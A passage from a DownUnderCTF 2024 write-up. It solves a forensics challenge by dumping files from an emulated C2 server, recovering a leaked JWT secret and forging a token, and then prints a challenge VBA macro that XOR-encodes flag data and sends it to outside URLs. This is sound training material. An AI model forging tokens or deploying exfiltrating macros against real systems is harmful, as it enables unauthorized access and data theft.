+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240707140046436.png" alt="image-20240707140046436"></p>
+<p>When I captured a HAR file, I found that a JWT token is generated at login, and the flag is requested by sending a POST request to <code>/api/flag</code> using that JWT token.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710225240385.png" alt="image-20240710225240385"></p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710225317328.png" alt="image-20240710225317328"></p>
+<p>When I decoded this token, it appeared to specify 0 as the <code>subject_id</code>.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710225446024.png" alt="image-20240710225446024"></p>
+<p>The response also stated that Subject 0 does not have permission to access it.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240710225527867.png" alt="image-20240710225527867"></p>
+<p>I tried to see whether I could tamper with the JWT token, but the <code>"alg:none" attack</code> did not seem to work.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711054607530.png" alt="image-20240711054607530"></p>
+<p>Reference: <a href="https://scgajge12.hatenablog.com/entry/jwt_security#31-%E3%82%A2%E3%83%AB%E3%82%B4%E3%83%AA%E3%82%BA%E3%83%A0alg%E3%81%AE%E6%93%8D%E4%BD%9C">An introduction to JWT from a security perspective - blog of morioka12</a></p>
+<p>When I checked the behavior of the C2 server again, I confirmed that issuing a GET request to list <code>/api/env/</code> returns random strings, as already seen.</p>
+<p>Also, when I analyzed the packet capture, I saw that sending a POST request to <code>/api/env/</code> reported that data had been uploaded using a random string as the filename.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711055306852.png" alt="image-20240711055306852"></p>
+<p>So, for now, I dumped all uploaded information with the following script.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">import</span> requests
+
+words = ["YeIzRgKdWkx6EhyH8FPtQinoUI42yR7B","SENmvOvr1rC4BQQ7ugTi2Mht9UXUFQQH","3b2NQO9CM7ZinEyVNQkwkVx5r684TIwl","AbZ9FbNDzJ5ACbGKJ8ezjdod2Jr4x0iW","eWnjieXEMQ7Bj6tpLluchBBH7sDsCt3M","hLJh9TRNut3rSLWJQ6CsGs3OuNjmfYxb","M5ZU5KLyrjulq7QpLhKiJMwRrAMq3MZq","1awDrBxaMbwAhOcvfyntbliw3qanrSKT","FIJRM8kwWj1ye4JwPHg7IJg7PxJBtoXX","iu19ErtsjrQgTMohSnGJ46iMVai9ONOZ","2ervnWvp24g0pHZ81V3W9j2k0NmrkY1Z","T4yLN35GKLhxTgaykWxdgROCAwIBE3FO","HW8UkDvnQ8HFrTkyLHOIMMwywiTvCwfS","Cc5LKVk8n2N6F5BD9shXDlBX0NYG5RP3","YB64wqRiqblY7Bhk2z03bvwYLF9pk8o8","OxcOm5DyESp49smKwYmb6N9sr2yjZPv3","khmmeFNPFAhizYWKyvYMnLA7GVsJNvDt","Q3aoz6KBVGScMKS1Jfr6ewy9ix8q9elJ","jwbZUL8C5rj7DeuCEKZBGokgEh4ujMk1","LlqhKxf2yh8loi7ydfBBg18QKjDS33H0","kpSKlqhaNIL8g2EgACu3353i1p3Hh2CJ","n9tt6MNRJRoY8SIKqEoZnqxJpZmujQuR","1l4w5VOiIQ4pf7rid49GvvaXkhD5yIcw","ddl17btjos89HSpMlz4w1esNdp1BbPA7","jYyikfLWMl2nwZKLPZOI7yoX6Gsafj6Y","nx65kRioTaH87erafNtKaogarwPZYgn4","CU6ITn3A3r6PI089rdqbldt1MKSBOR8e","AYenVSd8ShOKt7in9tLAUTb1IPRminC4","BWO7KhzutnIAYRNdiUi6s4PMMheBFC4A","HlFqicDoJqA12cmHy8bnZd0GuSSqqL8q","8J71fW0218FzmBkF8ttefJrz7BpVtI8F","9QCWBIwQaNedL5NrTrymVUln0X9zDaPg","WbUwqhFlnuycALJgSSYb0VjeAgNtIhan","4GagZFf0emVWMqVZGuSQ0Wt3oesDqTId","hJgMfU0P4DZoXEQ3jPLmQqYrMcLL6tMq","Ie4Ct3weRbyqVZuU8D5WEJ9WzDaGkUeG","HBQW4v8Jx72LIeSA3gssnxODtUiR12iY","dlPoTSiQQhQW0LArsYjaXOlg5FhCECNX","1cLnEiDa0ZBFZMg0sRnB6uAGssFooEwd","h9ZZhUm8LRlXcTwSyPkhbyeH8WopzgK1","b6dQeUSvK6BaKu6hqGKjac1wljmECerf","vOW0m1zK5Ene3eEFxoYlGBDY6PhMG6Ug","4Hmer55iqHNq4fMbUgLTT96KDsceFHQz","TS9mqDcYUu9DUA1b9QoPqSeLMZFJNCKq","3zzwJVC13tWXVaBSwumerFZX10ZEwSx5","AL7Q1tqteIiAMoDAKLmx3PQ7uCtb1WCy","ggnR5ZzLSVr12T8k7cyRMAdlBuOLOQAr","w9SSZPc1qWUAGWE8pyLeB9XIRO79mzDs","u2YrePZCdoytCV6Eiund5dcubFdq2hPx","JShVnYgvoW5Lim3WL3qlqRMoTBGU4ATF","rnWQN9Hda8uDMoEqSdVGzvEtXuFJRZTT","u6dGg8b4YO8NylRJlTVnURjBxMlRmtVy","sD2esH8RTuqsD23PlfGCE0q5JdjnLb6t","ELfvFcLKnMyCwj7ruRbSkZKghcY4R2k6","xkzsLBLgP6dzDZYeiTzlwFpdsdS53fbg","L3VHzsrMHOPXtxfjsX9IEuMdWXiAN4lA","WGzrln1mR9mAgIYeCkkYZm5RIvdajkAi","9e1Y8jnY3j7Lkf8a03szPcqPqPDSGv6y","yTYSAZPsUbDCZbOg6XYBlFm7q6G4v3aq","rDmj6xnsGnm0MJQHvpuSbSXmkvanFQca","QFNahJX4von8pvpS5cy6bh2tyWGEcJwK","4LulvNMUoxwKcKXZm7DQxGOyZmUDAxn7","OiGiv5uCIyfNlTf0iePAiNe6lX3pVvJ7","nY8G2nYcKhvEJ5s2BD4SHECmTKKn1CSL","1K4qLxDn5gLF6gzcbetXP6HqGpghXmcI","4B4feCWkGFTlsoBI8Nxca380Xyv9sfA6","cDg0B5zh6q632VASxaeXNejqBABNFpWE","jZN0vVGts01Zr0xIJ6o2b6InEolghLr5","D8YzDAIwPFfLxwFcoCZSW02NzAoRM0lo","YCtiLWwcqptffHjTurKWv0zWlm87upmg","iSf2RPy3sdNeP6roA80UkxgqMrkOoXdf","nQD8z2wBoGOyIZ0311jUWAF0YlXsvg41","8ChT1ap67PVswJSBp6l7K8XLB8xlu89t","h83hTYu1lSFrhnMn1YrUxXdhRyy7lITP","oIjgXMJi0VvqTTvEY4G6ys7BjbQD9bpD","sd8CGK9j5eD0G8UUp0UkdgLc7tjxbkom","gSsaLGJVrbCvhXDa2tsgR9tZpzfd7gbS","GMBb01VPPfnMxJJTANYwfYnckBv0tB2w","JcMLJHRDcwmZ7T4OyoKZHg3A952Rbc3L","fLJBKWU3l5o7N1XxxVlG4JwyHCDqhJFY","ABgupVqa3fWHnbF6u4JH2tIzn4nuXf8e","1rJ4C9rcoWaW40fZEGA4vUY11azYLw04","aOLKa8rN9em0kQ0sfLeoRmVXY7L17Il1","6FND9ZASwt4GYHLuoCwFZ6JXYcYHuAh2","PqGpPjPKySbkf9tZkLS2X63xMHCwNUto","lNcHGKv23aHR7BApWAC0uOz067fmOaM6","60rV2f60cvJW5FXPf6RwdqSz2nKeJ5Nz","OZS5oCbUw8B0MtdSwxIkOHKn2N9xJhBw"]
+<span style="color:var(--astro-code-token-keyword)">with</span> <span style="color:var(--astro-code-token-function)">open</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"out.txt"</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">"w"</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">as</span> f<span style="color:var(--astro-code-token-punctuation)">:</span>
+    <span style="color:var(--astro-code-token-keyword)">for</span> word <span style="color:var(--astro-code-token-keyword)">in</span> words<span style="color:var(--astro-code-token-punctuation)">:</span>
+        response <span style="color:var(--astro-code-token-keyword)">=</span> requests<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">get</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-keyword)">f</span><span style="color:var(--astro-code-token-string-expression)">"https://forensics-emuc2-b6abd8652aa4.2024.ductf.dev/api/env/</span><span style="color:var(--astro-code-token-constant)">{</span><span style="color:var(--astro-code-token-punctuation)">word</span><span style="color:var(--astro-code-token-constant)">}</span><span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+        f<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">write</span><span style="color:var(--astro-code-token-punctuation)">(response.text)</span>
+</code></pre>
+<p>While digging through the dumped files, I found information called <code>JWT_SECRET</code>.</p>
+<p>This appears to be the JWT secret key.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash">JWT_SECRET<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">3gHsCBkpZLi99zyiPqfY/NfFJqZzmNL4BAhYN8rAjRn49baTcnmyGISLD6T58XcWIUYrBfltI2iq2N6OHQSrfqBRFxFta61PvmnfRyn8Ep8T55lvLT8Es62kN3x35Bcb0OZmOGmM/zKf2qadcBq3Nbq1MiIVKJMz4w3JOk4orwFPtSNpNh8uaSQQUNMKTT6cvD9bvRvFNeeHYSPhDFwayPIRr5TJ+BpIRTUTfc1C3WCKoOuXCz2t+ISZo5yYwZ6U5w7NKFTTuDqMP/dXevkVykuntdej55XE3fsCP+UVFUT2JrY+Z9Q1aKTgavQR5smYVn93RlpbFwCoSStoANnoi</span>
+</code></pre>
+<p>With that, it seemed possible to use arbitrary data as a JWT token.</p>
+<p>Using the following script, I created a JWT token with <code>subject_id</code> changed to 1.</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">import</span> jwt
+payload <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-punctuation)">{</span><span style="color:var(--astro-code-token-string-expression)">"subject_id"</span><span style="color:var(--astro-code-token-punctuation)">:</span> <span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">,</span> <span style="color:var(--astro-code-token-string-expression)">"exp"</span><span style="color:var(--astro-code-token-punctuation)">:</span> <span style="color:var(--astro-code-token-constant)">1720649521</span><span style="color:var(--astro-code-token-punctuation)">}</span>
+secret <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-keyword)">r</span><span style="color:var(--astro-code-token-string-expression)">"3gHsCBkpZLi99zyiPqfY/NfFJqZzmNL4BAhYN8rAjRn49baTcnmyGISLD6T58XcWIUYrBfltI2iq2N6OHQSrfqBRFxFta61PvmnfRyn8Ep8T55lvLT8Es62kN3x35Bcb0OZmOGmM/zKf2qadcBq3Nbq1MiIVKJMz4w3JOk4orwFPtSNpNh8uaSQQUNMKTT6cvD9bvRvFNeeHYSPhDFwayPIRr5TJ</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-string-expression)">BpIRTUTfc1C3WCKoOuXCz2t</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-string-expression)">ISZo5yYwZ6U5w7NKFTTuDqMP/dXevkVykuntdej55XE3fsCP</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-string-expression)">UVFUT2JrY</span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-string-expression)">Z9Q1aKTgavQR5smYVn93RlpbFwCoSStoANnoi"</span>
+token <span style="color:var(--astro-code-token-keyword)">=</span> jwt<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">encode</span><span style="color:var(--astro-code-token-punctuation)">(payload, secret, algorithm</span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)">"HS512"</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+<span style="color:var(--astro-code-token-function)">print</span><span style="color:var(--astro-code-token-punctuation)">(token)</span>
+</code></pre>
+<p>When I used this to call <code>/api/flag</code>, I was able to obtain the correct flag as shown below.</p>
+<p><img src="/media/2024-07-06-ctf-ductf-2024/image-20240711060528407.png" alt="image-20240711060528407"></p>
+<h2 id="macro-magicforensic">Macro Magic(Forensic)</h2>
+<blockquote>
+<p>We managed to pull this excel spreadsheet artifact from one of our Outpost machines. Its got something sus happening under the hood. After opening we found and captured some suspicious traffic on our network. Can you find out what this traffic is and find the flag!</p>
+</blockquote>
+<p>The challenge provides a suspicious macro file and a packet capture as artifacts.</p>
+<p>For now, I used <code>olevba</code> to extract the script from the macro file.</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">olevba</span> <span style="color:var(--astro-code-token-string)">Monke.xlsm</span>
+</code></pre>
+<p>The code extracted from it was as follows.</p>
+<pre class="astro-code" data-language="vb" tabindex="0"><code class="language-visual"><span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">anotherThing</span>(B <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>, C <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>) <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> I <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Long</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> A <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">For</span> I <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-function)">Len</span>(B)
+        A <span style="color:var(--astro-code-token-keyword)">=</span> A <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-function)">Chr</span>(<span style="color:var(--astro-code-token-function)">Asc</span>(<span style="color:var(--astro-code-token-function)">Mid</span>(B, I, <span style="color:var(--astro-code-token-constant)">1</span>)) <span style="color:var(--astro-code-token-keyword)">Xor</span> <span style="color:var(--astro-code-token-function)">Asc</span>(<span style="color:var(--astro-code-token-function)">Mid</span>(C, (I <span style="color:var(--astro-code-token-keyword)">-</span> <span style="color:var(--astro-code-token-constant)">1</span>) <span style="color:var(--astro-code-token-keyword)">Mod</span> <span style="color:var(--astro-code-token-function)">Len</span>(C) <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">1</span>, <span style="color:var(--astro-code-token-constant)">1</span>)))
+    <span style="color:var(--astro-code-token-keyword)">Next</span> I
+    anotherThing <span style="color:var(--astro-code-token-keyword)">=</span> A
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+
+<span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">importantThing</span>()
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> tempString <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> tempInteger <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Integer</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> I <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Integer</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> J <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Integer</span>
+    <span style="color:var(--astro-code-token-keyword)">For</span> I <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-constant)">5</span>
+        <span style="color:var(--astro-code-token-function)">Cells</span>(I, <span style="color:var(--astro-code-token-constant)">2</span>).Value <span style="color:var(--astro-code-token-keyword)">=</span> WorksheetFunction.<span style="color:var(--astro-code-token-function)">RandBetween</span>(<span style="color:var(--astro-code-token-constant)">0</span>, <span style="color:var(--astro-code-token-constant)">1000</span>)
+    <span style="color:var(--astro-code-token-keyword)">Next</span> I
+    <span style="color:var(--astro-code-token-keyword)">For</span> I <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-constant)">5</span>
+        <span style="color:var(--astro-code-token-keyword)">For</span> J <span style="color:var(--astro-code-token-keyword)">=</span> I <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-constant)">1</span> <span style="color:var(--astro-code-token-keyword)">To</span> <span style="color:var(--astro-code-token-constant)">5</span>
+            <span style="color:var(--astro-code-token-keyword)">If</span> <span style="color:var(--astro-code-token-function)">Cells</span>(J, <span style="color:var(--astro-code-token-constant)">2</span>).Value <span style="color:var(--astro-code-token-keyword)">&lt;</span> <span style="color:var(--astro-code-token-function)">Cells</span>(I, <span style="color:var(--astro-code-token-constant)">2</span>).Value <span style="color:var(--astro-code-token-keyword)">Then</span>
+                tempString <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Cells</span>(I, <span style="color:var(--astro-code-token-constant)">1</span>).Value
+                <span style="color:var(--astro-code-token-function)">Cells</span>(I, <span style="color:var(--astro-code-token-constant)">1</span>).Value <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Cells</span>(J, <span style="color:var(--astro-code-token-constant)">1</span>).Value
+                <span style="color:var(--astro-code-token-function)">Cells</span>(J, <span style="color:var(--astro-code-token-constant)">1</span>).Value <span style="color:var(--astro-code-token-keyword)">=</span> tempString
+                tempInteger <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Cells</span>(I, <span style="color:var(--astro-code-token-constant)">2</span>).Value
+                <span style="color:var(--astro-code-token-function)">Cells</span>(I, <span style="color:var(--astro-code-token-constant)">2</span>).Value <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Cells</span>(J, <span style="color:var(--astro-code-token-constant)">2</span>).Value
+                <span style="color:var(--astro-code-token-function)">Cells</span>(J, <span style="color:var(--astro-code-token-constant)">2</span>).Value <span style="color:var(--astro-code-token-keyword)">=</span> tempInteger
+            <span style="color:var(--astro-code-token-keyword)">End If</span>
+        <span style="color:var(--astro-code-token-keyword)">Next</span> J
+    <span style="color:var(--astro-code-token-keyword)">Next</span> I
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+
+<span style="color:var(--astro-code-token-keyword)">Public Function </span><span style="color:var(--astro-code-token-function)">totalyFine</span>(A <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>) <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> B <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    B <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">Replace</span>(A, <span style="color:var(--astro-code-token-string-expression)">" "</span>, <span style="color:var(--astro-code-token-string-expression)">"-"</span>)
+    totalyFine <span style="color:var(--astro-code-token-keyword)">=</span> B
+<span style="color:var(--astro-code-token-keyword)">End Function</span>
+
+<span style="color:var(--astro-code-token-keyword)">Sub</span> <span style="color:var(--astro-code-token-function)">macro1</span>()
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> Path <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> wb <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Workbook</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> A <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> B <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> C <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> D <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> E <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> F <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> G <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> H <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> J <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> K <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> L <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> M <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> N <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> O <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> P <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> Q <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> R <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> S <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> T <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> U <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> V <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> W <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> X <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> Y <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> Z <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">String</span>
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> I <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Long</span>
+    N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+    K <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Yes"</span>
+    S <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Mon"</span>
+    U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(K)
+    V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+    D <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Ma"</span>
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"https://play.duc.tf/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+    superThing (J)
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://flag.com/"</span>
+    superThing (J)
+    G <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"key"</span>
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://play.duc.tf/"</span>
+    superThing (J)
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://en.wikipedia.org/wiki/Emu_War"</span>
+    superThing (J)
+    N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+    Path <span style="color:var(--astro-code-token-keyword)">=</span> ThisWorkbook.Path <span style="color:var(--astro-code-token-keyword)">&amp;</span> <span style="color:var(--astro-code-token-string-expression)">"\flag.xlsx"</span>
+    <span style="color:var(--astro-code-token-keyword)">Set </span>wb <span style="color:var(--astro-code-token-keyword)">=</span> Workbooks.<span style="color:var(--astro-code-token-function)">Open</span>(Path)
+    <span style="color:var(--astro-code-token-keyword)">Dim</span> valueA1 <span style="color:var(--astro-code-token-keyword)">As</span> <span style="color:var(--astro-code-token-constant)">Variant</span>
+    valueA1 <span style="color:var(--astro-code-token-keyword)">=</span> wb.<span style="color:var(--astro-code-token-function)">Sheets</span>(<span style="color:var(--astro-code-token-constant)">1</span>).<span style="color:var(--astro-code-token-function)">Range</span>(<span style="color:var(--astro-code-token-string-expression)">"A1"</span>).Value
+    <span style="color:var(--astro-code-token-function)">MsgBox</span> valueA1
+    wb.Close SaveChanges:<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-constant)">False</span>
+    F <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"gic"</span>
+    N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+    Q <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Flag: "</span> <span style="color:var(--astro-code-token-keyword)">&amp;</span> valueA1
+    H <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Try Harder"</span>
+    U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(H)
+    V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://downunderctf.com/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+    superThing (J)
+    W <span style="color:var(--astro-code-token-keyword)">=</span> S <span style="color:var(--astro-code-token-keyword)">+</span> G <span style="color:var(--astro-code-token-keyword)">+</span> D <span style="color:var(--astro-code-token-keyword)">+</span> F
+    O <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">doThing</span>(Q, W)
+    M <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">anotherThing</span>(O, W)
+    A <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">something</span>(O)
+    Z <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(O)
+    N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
+    P <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"Pterodactyl"</span>
+    U <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">forensics</span>(P)
+    V <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(U)
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://play.duc.tf/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> V
+    superThing (J)
+    T <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">totalyFine</span>(Z)
+    <span style="color:var(--astro-code-token-function)">MsgBox</span> T
+    J <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"http://downunderctf.com/"</span> <span style="color:var(--astro-code-token-keyword)">+</span> T
+    superThing (J)
+    N <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">importantThing</span>()
